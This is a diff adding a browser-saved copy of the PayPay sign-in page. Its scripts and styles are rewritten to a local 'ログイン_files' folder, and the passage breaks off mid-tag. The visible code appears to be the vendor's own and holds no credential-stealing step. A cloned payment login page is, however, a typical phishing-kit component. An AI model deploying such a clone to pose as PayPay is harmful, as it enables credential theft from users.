@@ -1,0 +1,275 @@
+<!DOCTYPE html>
+<!-- saved from url=(0115)https://www.paypay.ne.jp/app/account/sign-in?redirect=/app/p2p/HkjjNorPUN8QQ9Vs?pid=SMS%26link_key=HkjjNorPUN8QQ9Vs -->
+<html lang="ja" style="--hikari-font-size-base: 10px;"><head><meta http-equiv="Content-Type" content="text/html; charset=UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width,height=device-height,user-scalable=no,initial-scale=1,maximum-scale=1,minimum-scale=1,viewport-fit=cover"><meta name="robots" content="noindex"><style id="p2p-skeleton-style">div._p2p_skeleton_wrapper {
+        position: fixed;
+        top: 0;
+        left: 0;
+        width: 100%;
+        height: 100vh;
+        z-index: 10;
+        background: #fff;
+      }
+
+      div._p2p_skeleton_wrapper.hidden {
+        display: none;
+      }
+
+      div._p2p_skeleton_title_bar {
+        width: 100%;
+        background: #ffffff;
+        text-align: left;
+      }
+
+      div._p2p_skeleton_title_bar img {
+        width: 100px;
+        padding: 16px;
+      }</style><link rel="icon" href="https://cdn.assets.paypay.ne.jp/cdn/apps/prod/web/5-48-0/favicon.ico"><title>PayPay</title><script defer="" src="./ログイン_files/axios.min.js.ダウンロード"></script><script defer="" src="./ログイン_files/vue.global.prod.js.ダウンロード"></script><script defer="" src="./ログイン_files/vue-i18n.global.prod.min.js.ダウンロード"></script><script defer="" src="./ログイン_files/vue-router.global.prod.min.js.ダウンロード"></script><script defer="" src="./ログイン_files/vuex.global.prod.js.ダウンロード"></script><script id="sentry-script" src="./ログイン_files/bundle.tracing.min.js.ダウンロード" crossorigin="anonymous" defer="defer"></script><script>(function () {
+        try {
+          var regexp = /MSIE\s+(\d+)\.\d+/ig;
+          var m = regexp.exec(navigator.userAgent);
+          if(m) {
+            var major = parseInt(m[1], 10);
+            if (major && major < 10) {
+              window.location.href =
+                'https://static.paypay.ne.jp/pages/browser-upgrade/index-ie9.html';
+              return
+            } else if (major >= 10) {
+              window.location.href =
+                'https://static.paypay.ne.jp/pages/browser-upgrade/index.html';
+              return
+            }
+          }
+            var isIE11 = /MSIE 11|Trident\/7\.0/.test(navigator.userAgent);
+            if(isIE11){
+              window.location.href =
+                'https://static.paypay.ne.jp/pages/browser-upgrade/index.html';
+            }
+        } catch (e) {
+          console.log(e)
+        }
+      })()</script><script>(function () {
+        var apiPath10s = '/api/v1/custom-metrics/appLoadTimeout10S'
+        window.hasLoaded = false
+
+        function appMountHandler() {
+          window.hasLoaded = true
+          window.removeEventListener('app-mount', appMountHandler)
+        }
+
+        window.addEventListener('app-mount', appMountHandler, true)
+        setTimeout(function () {
+          if (!window.hasLoaded) {
+            try {
+              fetch(
+                '/portal' + apiPath10s,
+                {method: 'get'})
+            } catch (e) {
+              window.console.log('fetch failed to run')
+            }
+          }
+        }, 10000)
+      })()</script><script>function getCustomAgent() {
+        return (
+          window.navigator.userAgent
+            .split(' ')
+            .find(string => string.includes('jp.pay2.app')) || ''
+        )
+      }
+
+      function isIOS() {
+        const customAgent = getCustomAgent()
+        return (
+          customAgent.includes('ios') ||
+          ((/iPad|iPhone|iPod/.test(navigator.platform) ||
+            (navigator.platform === 'MacIntel' &&
+              navigator.maxTouchPoints > 1)) &&
+            !window.MSStream)
+        )
+      }
+
+      function isAndroid() {
+        const customAgent = getCustomAgent()
+        return customAgent.includes('android') || /Android/.test(navigator.userAgent)
+      }
+
+      function checkIfEOS() {
+        const MINIMUM_IOS_VERSION = 16
+        const MINIMUM_ANDROID_VERSION = 9
+
+        const iosVersionRegex = /ip[honead]{2,4}\b.*os ([\d_]+) like mac/i
+        const androidVersionRegex = /android[-/ ]?([\d.]*)/i
+
+        // if ios
+        if (isIOS()) {
+          const res = iosVersionRegex.exec(window.navigator.userAgent)
+          if (!res || !res[1]) return false
+
+          const osVersion = res[1].split('.').map((s) => parseInt(s))
+          if (osVersion[0] < MINIMUM_IOS_VERSION) return true
+        }
+
+        // if android
+        if (isAndroid()) {
+          const res = androidVersionRegex.exec(window.navigator.userAgent)
+          if (!res || !res[1]) return false
+
+          const osVersion = res[1].split('_').map((s) => parseInt(s))
+          if (osVersion[0] < MINIMUM_ANDROID_VERSION) return true
+        }
+
+        return false
+      }
+
+      function getCookieByName(name) {
+        const cookies = decodeURIComponent(document.cookie).split(";")
+        for (let i = 0; i < cookies.length; i++) {
+          const item = cookies[i].trim()
+          const exp = '^' + name + '=(.*)'
+          const regExp = new RegExp(exp)
+          const result = regExp.exec(item)
+          if (result) {
+            return result[1]
+          }
+        }
+        return ''
+      }
+
+      setTimeout(function () {
+
+        const IGNORE_PATH = ['/app/pre-auth/embed/history', '/app/channel/embed/rate-review']
+
+        if (!window.hasLoaded) {
+          try {
+            if (!IGNORE_PATH.includes(window.location.pathname) && checkIfEOS()) {
+              const isSTGorQA = /(stg\-www|qa\.stg).+paypay.+jp/.test(window.location.hostname)
+              const host = isSTGorQA
+                ? 'https://static.paypay-corp.co.jp'
+                : 'https://static.paypay.ne.jp'
+
+              const locale = getCookieByName('Lang')
+              const fontSize = getCookieByName('FontSize')
+
+              window.location.href = host + '/pages/end-of-support/index.html?' + 'lang=' + locale + '&fontSize=' + fontSize
+            }
+          } catch (e) {
+            // do nothing
+          }
+        }
+      }, 5000)</script><link rel="preload" fetchpriority="high" href="https://static.paypay.ne.jp/font/Graphik-Regular-Web.woff2" as="font" type="font/woff2" crossorigin=""><link rel="preload" fetchpriority="high" href="https://static.paypay.ne.jp/font/Graphik-Semibold-Web.woff2" as="font" type="font/woff2" crossorigin=""><script>window.__prefetch = window.__prefetch || {};
+          window.__prefetch.__P2P_CHUNK_URLS__ = ["https://cdn.assets.paypay.ne.jp/cdn/apps/prod/web/5-48-0/static/css/p2p-page.f1399f0f.css","https://cdn.assets.paypay.ne.jp/cdn/apps/prod/web/5-48-0/p2p-page.f1399f0f6f4797c4.css","https://cdn.assets.paypay.ne.jp/cdn/apps/prod/web/5-48-0/static/js/p2p-page.4e583c4d.js"];</script><script>(function(){"use strict";const t=["dotlottie-player.mjs","chunk-ODPU3M3Y.mjs","chunk-TRZ6EGBZ.mjs","chunk-HDDX7F4A.mjs","chunk-ZWH2ESXT.mjs","lottie_svg-MJGYILXD-NRTSROOT.mjs"];function e(t,e){if(document.querySelector(`link[href="${t}"]`))return;const n=document.createElement("link");n.rel=e.rel,e.as&&(n.as=e.as),e.fetchpriority&&n.setAttribute("fetchpriority",e.fetchpriority),n.href=t,document.head.appendChild(n)}function n(){for(const n of t){const t=`https://cdn.assets.paypay.ne.jp/cdn/libs/@dotlottie/player-component/${n}`;e(t,{rel:"modulepreload",fetchpriority:"high"})}}function o(){const t="https://cdn.assets.paypay.ne.jp/cdn/libs/lottie@5.12.2/lottie_light.min.js";e(t,{rel:"preload",as:"script",fetchpriority:"high"})}async function i(t){const e=await fetch(t,{credentials:"same-origin",priority:"high"});return e.json()}function r(){const t=window.localStorage.getItem("uuid");if(t)return t;const e=crypto.randomUUID();return window.localStorage.setItem("uuid",e),e}const c="/app/v2/p2p-api",a="/app/v1",s="/app/v1/bff";function p(t){return t&&t.header&&"S0000"===t.header.resultCode}function d(t){return t&&t.header&&"S0000"===t.header.resultCode}async function u(t){try{const e=new URLSearchParams({verificationCode:t,client_uuid:r()}),n=await i(`${c}/getP2PLinkInfo?${e}`);return[p(n),n,void 0]}catch(e){return[!1,void 0,e]}}async function f(){try{const t=await i(`${a}/getUserProfile`);return[d(t),t]}catch(t){return!1}}async function h(){try{const t=await i(`${s}/getGlobalServiceStatus`);return[d(t),t]}catch{return[!1,void 0]}}async function l(t){const[e,n]=t;if(!e||!n?.payload?.message?.data?.theme)return{};const o=n.payload.message.data.theme,i=[o.backgroundAnimationUrl].filter(t=>"string"===typeof t&&t.endsWith(".json")),r={};for(const c of i)try{const t=await fetch(c,{priority:"high"});r[c]=await t.json()}catch{}return r}function m(){const t=window.__prefetch.__P2P_CHUNK_URLS__;if(t)for(const e of t){const t=document.createElement("link");t.rel="preload",t.as=e.endsWith(".css")?"style":"script",t.href=e,document.head.appendChild(t)}}function y(t){const e=u(t),n=Promise.all([e,f(),h()]).then(([t,e,n])=>({p2pLinkInfo:t,userProfile:e,globalServiceStatus:n}));window.__prefetch=window.__prefetch||{},window.__prefetch.p2pLottieAnimations=e.then(l),window.__prefetch.p2p={verificationCode:t,promise:n,consumed:!1}}function w(){const t=window.location.pathname,e="/app/",i=t.match(new RegExp(`^${e}p2p/(?:passcode/)?([^/]+)$`));if(i&&"expired"!==i[1]){const t=i[1];m(),y(t),n(),o()}}w()})();</script><link rel="preload" as="style" href="https://cdn.assets.paypay.ne.jp/cdn/apps/prod/web/5-48-0/static/css/p2p-page.f1399f0f.css"><link rel="preload" as="style" href="./ログイン_files/p2p-page.f1399f0f6f4797c4.css"><link rel="preload" as="script" href="https://cdn.assets.paypay.ne.jp/cdn/apps/prod/web/5-48-0/static/js/p2p-page.4e583c4d.js"><link rel="modulepreload" fetchpriority="high" href="https://cdn.assets.paypay.ne.jp/cdn/libs/@dotlottie/player-component/dotlottie-player.mjs"><link rel="modulepreload" fetchpriority="high" href="https://cdn.assets.paypay.ne.jp/cdn/libs/@dotlottie/player-component/chunk-ODPU3M3Y.mjs"><link rel="modulepreload" fetchpriority="high" href="https://cdn.assets.paypay.ne.jp/cdn/libs/@dotlottie/player-component/chunk-TRZ6EGBZ.mjs"><link rel="modulepreload" fetchpriority="high" href="https://cdn.assets.paypay.ne.jp/cdn/libs/@dotlottie/player-component/chunk-HDDX7F4A.mjs"><link rel="modulepreload" fetchpriority="high" href="https://cdn.assets.paypay.ne.jp/cdn/libs/@dotlottie/player-component/chunk-ZWH2ESXT.mjs"><link rel="modulepreload" fetchpriority="high" href="https://cdn.assets.paypay.ne.jp/cdn/libs/@dotlottie/player-component/lottie_svg-MJGYILXD-NRTSROOT.mjs"><link rel="preload" as="script" fetchpriority="high" href="./ログイン_files/lottie_light.min.js.ダウンロード"><script defer="defer" src="./ログイン_files/npm.paypay-af52b480.9a5a60bb.js.ダウンロード" type="module"></script><script defer="defer" src="./ログイン_files/npm.paypay-76395223.1954ac4c.js.ダウンロード" type="module"></script><script defer="defer" src="./ログイン_files/npm.paypay-9aea6ecd.705c2a4a.js.ダウンロード" type="module"></script><script defer="defer" src="./ログイン_files/npm.core-js-7a6313df.b529344d.js.ダウンロード" type="module"></script><script defer="defer" src="./ログイン_files/npm.core-js-b90b0ef6.fd49565d.js.ダウンロード" type="module"></script><script defer="defer" src="./ログイン_files/npm.babel.38983924.js.ダウンロード" type="module"></script><script defer="defer" src="./ログイン_files/npm.firebase.776d301f.js.ダウンロード" type="module"></script><script defer="defer" src="./ログイン_files/app-49eac513.efde73eb.js.ダウンロード" type="module"></script><script defer="defer" src="./ログイン_files/app-b6ebefd2.f12b3981.js.ダウンロード" type="module"></script><script defer="defer" src="./ログイン_files/app-d87c119a.d4d3363b.js.ダウンロード" type="module"></script><script defer="defer" src="./ログイン_files/app-d572abb7.3d9e9800.js.ダウンロード" type="module"></script><script defer="defer" src="./ログイン_files/app-290eea8e.200fbbeb.js.ダウンロード" type="module"></script><style>
+            @font-face{font-family:Graphik;font-display:swap;font-weight:300;src:url(https://static.paypay.ne.jp/font/Graphik-Regular-Web.woff2) format("woff2"),url(https://static.paypay.ne.jp/font/Graphik-Regular-Web.woff) format("woff")}@font-face{font-family:Graphik;font-display:swap;font-weight:400;src:url(https://static.paypay.ne.jp/font/Graphik-Regular-Web.woff2) format("woff2"),url(https://static.paypay.ne.jp/font/Graphik-Regular-Web.woff) format("woff")}@font-face{font-family:Graphik;font-display:swap;font-weight:600;src:url(https://static.paypay.ne.jp/font/Graphik-Semibold-Web.woff2) format("woff2"),url(https://static.paypay.ne.jp/font/Graphik-Semibold-Web.woff) format("woff")}@font-face{font-family:Graphik;font-display:swap;font-weight:700;src:url(https://static.paypay.ne.jp/font/Graphik-Semibold-Web.woff2) format("woff2"),url(https://static.paypay.ne.jp/font/Graphik-Semibold-Web.woff) format("woff")}:root{--color-gray-300:#dee2e6;--color-gray-700:#495057;--color-red-01:#bd3d1b;--color-gray:#e6e6e6;--color-white:#fff;--color-gold:#d5b360;--color-gold-pressed:#c0a156;--color-blue-01:#0076cc;--color-blue-07:#c3e3fd;--color-blue-08:#e4f0fb;--color-gold-08:#f7eed8;--color-gold-07:#efdcb1;--color-gold-04:#c4a040;--color-gold-06:#e0c88e;--color-gold-05:#d5b360;--color-gold-02:#9f7b00;--color-charcoal-4:#bababa;--color-charcoal-5:#ddd;--color-charcoal-6:#eee;--color-error:#fd5c5c;--border-radius-btn:8px;--icon-border-color:#0000001f;--border-color:#ddd;--border-nav-color:#f1f3f4;--color-basil-01:#20bf7a;--color-guide:#7b7b7b;--color-primary-blue:#3895ff;--color-primary-text:#242323;--color-primary-blue-pressed:#3286e5;--color-secondary-text:#606060;--color-background-secondary:#f7f7f7;--color-sub-text:#909090;--color-tertiary-text:#909090;--color-disabled:#eee;--color-light-pink:#fcf3f1;--color-light-orange:#ffe8e1;--color-yellow:#f4cf00;--color-gray-medium:#909090;--color-orange:#ffb900;--donation-card-color:var(--color-light-pink);--donation-border-color:var(--color-light-orange);--donation-primary-color:var(--color-primary-blue);--donation-cta-color:var(--color-primary-blue);--donation-font-color:var(--color-blue-01);--donation-fallback-color:var(--color-blue-08);--remittance-card-color:var(--color-gold-08);--remittance-border-color:var(--color-gold-07);--remittance-primary-color:var(--color-gold-04);--remittance-cta-color:var(--color-gold-05);--remittance-font-color:var(--color-gold-02);--remittance-fallback-color:var(--color-gold-08);--label-status-green:var(--color-basil-01);--label-status-red:var(--color-error);--label-status-yellow:var(--color-yellow);--label-status-gray:var(--color-gray-medium);--label-topup-recomendation:var(--color-orange)}:root{--color-gray-300:#dee2e6;--color-gray-700:#495057;--color-red-01:#bd3d1b;--color-gray:#e6e6e6;--color-white:#fff;--color-gold:#d5b360;--color-gold-pressed:#c0a156;--color-blue-01:#0076cc;--color-blue-07:#c3e3fd;--color-blue-08:#e4f0fb;--color-gold-08:#f7eed8;--color-gold-07:#efdcb1;--color-gold-04:#c4a040;--color-gold-06:#e0c88e;--color-gold-05:#d5b360;--color-gold-02:#9f7b00;--color-charcoal-4:#bababa;--color-charcoal-5:#ddd;--color-charcoal-6:#eee;--color-error:#fd5c5c;--border-radius-btn:8px;--icon-border-color:#0000001f;--border-color:#ddd;--border-nav-color:#f1f3f4;--color-basil-01:#20bf7a;--color-guide:#7b7b7b;--color-primary-blue:#3895ff;--color-primary-text:#242323;--color-primary-blue-pressed:#3286e5;--color-secondary-text:#606060;--color-background-secondary:#f7f7f7;--color-sub-text:#909090;--color-tertiary-text:#909090;--color-disabled:#eee;--color-light-pink:#fcf3f1;--color-light-orange:#ffe8e1;--color-yellow:#f4cf00;--color-gray-medium:#909090;--color-orange:#ffb900;--points-secondary-light:var(--color-charcoal-4);--points-secondary-dark:var(--color-secondary-text);--points-teritiary:var(--color-sub-text);--points-secondary-bg:var(--color-background-secondary);--points-modal-border:#cecece;--points-invest:var(--color-basil-01);--points-modal-inactive-border:var(--color-charcoal-5);--points-tooltip-border:#badaff;--points-tooltip-bg:#e5f1ff;--points-error:var(--color-error)}:root{--hikari-color-text-primary:#242323;--hikari-color-text-secondary:#606060;--hikari-color-text-sub:#909090;--hikari-color-text-empty:#bababa;--hikari-color-text-white:#fff;--hikari-color-text-error:#fd5c5c;--hikari-color-text-success:#20bf7a;--hikari-color-text-attention:#f88600;--hikari-color-text-link:#3895ff;--hikari-color-text-accent:#002970;--hikari-color-border-default:#ddd;--hikari-color-border-darker:#bababa;--hikari-color-border-button:#3895ff;--hikari-color-border-image-border-05:rgba(0,0,0,.05);--hikari-color-border-white:#fff;--hikari-color-background-main:#fff;--hikari-color-background-overlay:rgba(0,0,0,.6);--hikari-color-background-secondary:#f7f7f7;--hikari-color-icon-main:#002970;--hikari-color-icon-secondary:#3895ff;--hikari-color-icon-white:#fff;--hikari-color-icon-default:#606060;--hikari-color-icon-inactive:#bababa;--hikari-color-global-pay-pay-red:#f03;--hikari-color-global-cherry-1:#fa1919;--hikari-color-global-cherry-2:#fd5c5c;--hikari-color-global-cherry-3:#ffb2b2;--hikari-color-global-cherry-4:#ffe5e5;--hikari-color-global-orange-1:#fc6600;--hikari-color-global-orange-2:#ff954c;--hikari-color-global-orange-3:#ffba8b;--hikari-color-global-orange-4:#fff0e5;--hikari-color-global-mango-1:#ffb900;--hikari-color-global-mango-2:#ffc733;--hikari-color-global-mango-3:#ffe39a;--hikari-color-global-mango-4:#fff7e5;--hikari-color-global-lime-1:#56d32a;--hikari-color-global-lime-2:#79d957;--hikari-color-global-lime-3:#bcf1a9;--hikari-color-global-lime-4:#e5f7df;--hikari-color-global-basil-1:#20bf7a;--hikari-color-global-basil-2:#52cc97;--hikari-color-global-basil-3:#a1e5c8;--hikari-color-global-basil-4:#dff7ed;--hikari-color-global-mint-1:#00c2c2;--hikari-color-global-mint-2:#41d9d9;--hikari-color-global-mint-3:#8ae7e7;--hikari-color-global-mint-4:#dff7f7;--hikari-color-global-soda-1:#00b8f5;--hikari-color-global-soda-2:#33cdff;--hikari-color-global-soda-3:#baeeff;--hikari-color-global-soda-4:#e5f8ff;--hikari-color-global-corn-flower-1:#3895ff;--hikari-color-global-corn-flower-2:#4da0ff;--hikari-color-global-corn-flower-3:#badaff;--hikari-color-global-corn-flower-4:#e5f1ff;--hikari-color-global-grape-1:#7921a3;--hikari-color-global-grape-2:#9047b2;--hikari-color-global-grape-3:#d9b0ec;--hikari-color-global-grape-4:#f7e5ff;--hikari-color-global-berry-1:#002970;--hikari-color-global-berry-2:#2455aa;--hikari-color-global-berry-3:#bbcff2;--hikari-color-global-berry-4:#ddeafe;--hikari-color-global-peach-1:#f23099;--hikari-color-global-peach-2:#ff4cad;--hikari-color-global-peach-3:#ffb4dd;--hikari-color-global-peach-4:#ffe5f3;--hikari-color-global-p2-p-send:#ff7c6e;--hikari-color-global-charcoal-01:#242323;--hikari-color-global-charcoal-02:#606060;--hikari-color-global-charcoal-03:#909090;--hikari-color-global-charcoal-04:#bababa;--hikari-color-global-charcoal-05:#ddd;--hikari-color-global-charcoal-06:#eee;--hikari-color-global-charcoal-07:#f7f7f7;--hikari-color-global-charcoal-08:#fff;--hikari-color-transparent-black-8:rgba(0,0,0,.08);--hikari-color-transparent-black-12:rgba(0,0,0,.12);--hikari-color-transparent-black-16:rgba(0,0,0,.16);--hikari-color-transparent-black-24:rgba(0,0,0,.24);--hikari-color-transparent-black-48:rgba(0,0,0,.48);--hikari-color-transparent-white-8:hsla(0,0%,100%,.08);--hikari-color-transparent-white-12:hsla(0,0%,100%,.12);--hikari-color-transparent-white-16:hsla(0,0%,100%,.16);--hikari-color-transparent-white-24:hsla(0,0%,100%,.24);--hikari-color-transparent-white-48:hsla(0,0%,100%,.48);--hikari-color-status-pressed-error:#e35353;--hikari-color-status-failed:#909090;--hikari-color-status-disabled:#ddd;--hikari-color-status-error:#fd5c5c;--hikari-color-status-success:#20bf7a;--hikari-color-status-attention:#ffb900;--hikari-color-status-pressed-attention:#e5a600;--hikari-color-status-pressed-primary:#3286e5;--hikari-font-size-9:.9rem;--hikari-font-size-10:1rem;--hikari-font-size-11:1.1rem;--hikari-font-size-12:1.2rem;--hikari-font-size-14:1.4rem;--hikari-font-size-16:1.6rem;--hikari-font-size-18:1.8rem;--hikari-font-size-20:2rem;--hikari-font-size-base:10px;--hikari-font-line-height-default-scale:1.5;--hikari-font-line-height-medium-scale:1.6;--hikari-font-line-height-default:24px;--hikari-font-line-height-medium:22px;--hikari-font-line-height-label-2:18px;--hikari-font-family:"Graphik","Hiragino Sans","Hiragino Kaku Gothic ProN","Noto Sans","Noto Sans CJK JP","Noto Sans JP","Meiryo",sans-serif;--hikari-font-weight-bold-ios:600;--hikari-font-weight-bold-android:700;--hikari-border-banner:8px;--hikari-border-button:8px;--hikari-border-card:12px;--hikari-border-widget:12px;--hikari-border-toast:16px;--hikari-border-halfsheet:20px;--hikari-shadow-s:0px 2px 6px 0px rgba(0,0,0,.06);--hikari-shadow-m:0px 4px 12px 0px rgba(0,0,0,.08);--hikari-shadow-on-image:0px 4px 12px 0px rgba(0,0,0,.12);--hikari-shadow-halfsheet:0px -8px 16px 0px rgba(0,0,0,.08);--hikari-spacing-2:2px;--hikari-spacing-4:4px;--hikari-spacing-8:8px;--hikari-spacing-12:12px;--hikari-spacing-16:16px;--hikari-spacing-20:20px;--hikari-spacing-24:24px;--hikari-spacing-32:32px;--hikari-spacing-40:40px;--hikari-spacing-48:48px;--hikari-spacing-56:56px;--hikari-spacing-64:64px;--hikari-spacing-72:72px}html{font-size:var(--hikari-font-size-base)}#app{-webkit-font-smoothing:antialiased;-moz-osx-font-smoothing:grayscale;text-align:center}:root{--size-touchArea:44px;--size-icon-large:28px;--size-icon-default:24px;--size-icon-small:20px;--size-border-default:1px;--shadow-down-high:0px 8px 20px 0px rgba(0,0,0,.3);--shadow-down-middle:0px 6px 15px 0px rgba(0,0,0,.15);--shadow-down-low:0px 2px 6px 0px rgba(0,0,0,.08);--shadow-up-high:0px -8px 20px 0px rgba(0,0,0,.3);--shadow-up-middle:0px -6px 15px 0px rgba(0,0,0,.15);--shadow-up-low:0px -2px 6px 0px rgba(0,0,0,.08);--ratio-image-landscape:50%;--ratio-banner-landscape:50%;--ratio-banner-rectangle:62%;--ratio-banner-square:100%;--radius-circle:50%;--radius-halfSheet:20px;--radius-button:8px;--radius-card:8px;--gradient-kyc:linear-gradient(270deg,#45e2ff,#00b9f5);--gradient-paypaySky:linear-gradient(90deg,#57a4ff,#00b9f5);--gradient-paypayHome:linear-gradient(180deg,#ff946c,#ff3b62);--font-family-default:"Graphik","Hiragino Sans","Hiragino Kaku Gothic ProN","Noto Sans","Noto Sans CJK JP","Noto Sans JP","Meiryo",sans-serif;--font-weight-bold-android:700;--font-weight-bold-ios:600;--font-weight-default:300;--font-size-20:20;--font-size-18:18;--font-size-16:16;--font-size-14:14;--font-size-12:12;--font-size-11:11;--font-size-10:10;--font-lineHeight-default:1.5;--color-background-overlay:rgba(0,0,0,.6);--color-border-image:rgba(0,0,0,.05);--color-text-attention:#f88600;--color-global-peach-4:#ffe5f3;--color-global-peach-3:#ffb4dd;--color-global-peach-2:#ff4cad;--color-global-peach-1:#f23099;--color-global-grape-4:#f7e5ff;--color-global-grape-3:#d9b0ec;--color-global-grape-2:#9047b2;--color-global-grape-1:#7921a3;--color-global-berry-4:#ddeafe;--color-global-berry-3:#bbcff2;--color-global-berry-2:#2455aa;--color-global-berry-1:#002970;--color-global-cornFlower-4:#e5f1ff;--color-global-cornFlower-3:#badaff;--color-global-cornFlower-2:#4da0ff;--color-global-cornFlower-1:#3895ff;--color-global-soda-4:#e5f8ff;--color-global-soda-3:#baeeff;--color-global-soda-2:#33cdff;--color-global-soda-1:#00b8f5;--color-global-mint-4:#dff7f7;--color-global-mint-3:#8ae7e7;--color-global-mint-2:#41d9d9;--color-global-mint-1:#00c2c2;--color-global-basil-4:#dff7ed;--color-global-basil-3:#a1e5c8;--color-global-basil-2:#52cc97;--color-global-basil-1:#20bf7a;--color-global-lime-4:#e5f7df;--color-global-lime-3:#bcf1a9;--color-global-lime-2:#79d957;--color-global-lime-1:#56d32a;--color-global-mango-4:#fff7e5;--color-global-mango-3:#ffba8b;--color-global-mango-2:#ffc733;--color-global-mango-1:#ffb900;--color-global-orange-4:#fff0e5;--color-global-orange-3:#ffba8b;--color-global-orange-2:#ff954c;--color-global-orange-1:#fc6600;--color-global-cherry-4:#ffe5e5;--color-global-cherry-3:#ffb2b2;--color-global-cherry-2:#fd5c5c;--color-global-cherry-1:#fa1919;--color-global-paypayRed:#f03;--color-global-charcoal-8:#fff;--color-global-charcoal-7:#f7f7f7;--color-global-charcoal-6:#eee;--color-global-charcoal-5:#ddd;--color-global-charcoal-4:#bababa;--color-global-charcoal-3:#909090;--color-global-charcoal-2:#606060;--color-global-charcoal-1:#242323;--color-icon-inactive:var(--color-global-charcoal-3);--color-icon-default:var(--color-global-charcoal-2);--color-icon-white:var(--color-global-charcoal-8);--color-icon-secondary:var(--color-global-cornFlower-1);--color-icon-cornFlower:var(--color-global-cornFlower-1);--color-icon-main:var(--color-global-berry-1);--color-icon-berry:var(--color-global-berry-1);--color-background-secondary:var(--color-global-charcoal-7);--color-background-main:var(--color-global-charcoal-8);--color-border-divider:var(--color-global-charcoal-7);--color-border-white:var(--color-global-charcoal-8);--color-border-default:var(--color-global-charcoal-5);--color-border-frame:var(--color-global-charcoal-5);--color-border-darker:var(--color-global-charcoal-4);--color-border-charcoal:var(--color-global-charcoal-4);--color-border-button:var(--color-global-cornFlower-1);--color-status-disabled:var(--color-global-charcoal-4);--color-status-attention:var(--color-global-mango-1);--color-status-failed:var(--color-global-charcoal-3);--color-status-success:var(--color-global-basil-1);--color-status-error:var(--color-global-cherry-1);--color-text-accent:var(--color-global-berry-1);--color-text-success:var(--color-global-basil-1);--color-text-link:var(--color-global-cornFlower-1);--color-text-error:var(--color-global-cherry-1);--color-text-white:var(--color-global-charcoal-8);--color-text-disabled:var(--color-global-charcoal-4);--color-text-empty:var(--color-global-charcoal-4);--color-text-subtext:var(--color-global-charcoal-3);--color-text-secondary:var(--color-global-charcoal-2);--color-text-primary:var(--color-global-charcoal-1);--color-global-white:var(--color-global-charcoal-8);--color-global-black:var(--color-global-charcoal-1);--HalfSheetHeader-border-color:#eee;--HalfSheet-footer-shadow:0px 0px 15px rgba(0,0,0,.1)}*{box-sizing:border-box;padding:0;margin:0}html{font-size:12px;-webkit-touch-callout:none;-webkit-overflow-scrolling:touch}html{font-family:Graphik,Hiragino Sans,Hiragino Kaku Gothic ProN,Noto Sans,Noto Sans CJK JP,Noto Sans JP,Meiryo,sans-serif}body,html{background-color:#fff}body{height:100%;min-height:100vh;padding:constant(safe-area-inset-top) constant(safe-area-inset-right) constant(safe-area-inset-bottom) constant(safe-area-inset-left);padding:env(safe-area-inset-top) env(safe-area-inset-right) env(safe-area-inset-bottom) env(safe-area-inset-left)}@media (-ms-high-contrast:none){html{font-family:Graphik,Hiragino Sans,Hiragino Kaku Gothic ProN,Noto Sans,Noto Sans CJK JP,Noto Sans JP,Meiryo,sans-serif}}
+          </style>
+          <link href="./ログイン_files/app-017397ff.e7f977f8.css" rel="stylesheet" as="style" onload="this.onload=null;this.rel=&#39;stylesheet&#39;">
+          <noscript><link href="https://cdn.assets.paypay.ne.jp/cdn/apps/prod/web/5-48-0/static/css/app-017397ff.e7f977f8.css" rel="stylesheet"></noscript><link href="./ログイン_files/app-017397ff.e7f977f8cdd0e053.css" rel="stylesheet" as="style" onload="this.onload=null;this.rel=&#39;stylesheet&#39;">
+          <noscript><link href="https://cdn.assets.paypay.ne.jp/cdn/apps/prod/web/5-48-0/app-017397ff.e7f977f8cdd0e053.css" rel="stylesheet"></noscript>
+          <script>(n=>{n.loadCSS||(n.loadCSS=function(){});var t,o=loadCSS.relpreload={};o.support=(()=>{var e;try{e=n.document.createElement("link").relList.supports("preload")}catch(t){e=!1}return function(){return e}})(),o.bindMediaToggle=function(t){var e=t.media||"all";function a(){t.addEventListener?t.removeEventListener("load",a):t.attachEvent&&t.detachEvent("onload",a),t.setAttribute("onload",null),t.media=e}t.addEventListener?t.addEventListener("load",a):t.attachEvent&&t.attachEvent("onload",a),setTimeout(function(){t.rel="stylesheet",t.media="only x"}),setTimeout(a,3e3)},o.poly=function(){if(!o.support())for(var t=n.document.getElementsByTagName("link"),e=0;e<t.length;e++){var a=t[e];"preload"!==a.rel||"style"!==a.getAttribute("as")||a.getAttribute("data-loadcss")||(a.setAttribute("data-loadcss",!0),o.bindMediaToggle(a))}},o.support()||(o.poly(),t=n.setInterval(o.poly,500),n.addEventListener?n.addEventListener("load",function(){o.poly(),n.clearInterval(t)}):n.attachEvent&&n.attachEvent("onload",function(){o.poly(),n.clearInterval(t)})),"undefined"!=typeof exports?exports.loadCSS=loadCSS:n.loadCSS=loadCSS})("undefined"!=typeof global?global:this);</script><script defer="defer" src="./ログイン_files/prefetch-legacy.3d8fb494.js.ダウンロード" nomodule=""></script><script defer="defer" src="./ログイン_files/npm.paypay-af52b480-legacy.241e1aec.js.ダウンロード" nomodule=""></script><script defer="defer" src="./ログイン_files/npm.paypay-76395223-legacy.29967b60.js.ダウンロード" nomodule=""></script><script defer="defer" src="./ログイン_files/npm.paypay-9aea6ecd-legacy.705c2a4a.js.ダウンロード" nomodule=""></script><script defer="defer" src="./ログイン_files/npm.babel-legacy.a0b665db.js.ダウンロード" nomodule=""></script><script defer="defer" src="./ログイン_files/npm.core-js-7a6313df-legacy.af7c6d30.js.ダウンロード" nomodule=""></script><script defer="defer" src="./ログイン_files/npm.core-js-b90b0ef6-legacy.15c75ea6.js.ダウンロード" nomodule=""></script><script defer="defer" src="./ログイン_files/npm.firebase-legacy.776d301f.js.ダウンロード" nomodule=""></script><script defer="defer" src="./ログイン_files/app-49eac513-legacy.efde73eb.js.ダウンロード" nomodule=""></script><script defer="defer" src="./ログイン_files/app-b6ebefd2-legacy.1fe46aa0.js.ダウンロード" nomodule=""></script><script defer="defer" src="./ログイン_files/app-d87c119a-legacy.f592f3a6.js.ダウンロード" nomodule=""></script><script defer="defer" src="./ログイン_files/app-d572abb7-legacy.d60f9fe3.js.ダウンロード" nomodule=""></script><script defer="defer" src="./ログイン_files/app-6c65bcfe-legacy.ce09c4ab.js.ダウンロード" nomodule=""></script><style data-emotion="css" data-s=""></style><link rel="stylesheet" type="text/css" href="./ログイン_files/p2p-page.f1399f0f6f4797c4.css"><script type="text/javascript" src="./ログイン_files/lottie_light.min.js.ダウンロード"></script><script src="./ログイン_files/js" async=""></script><link 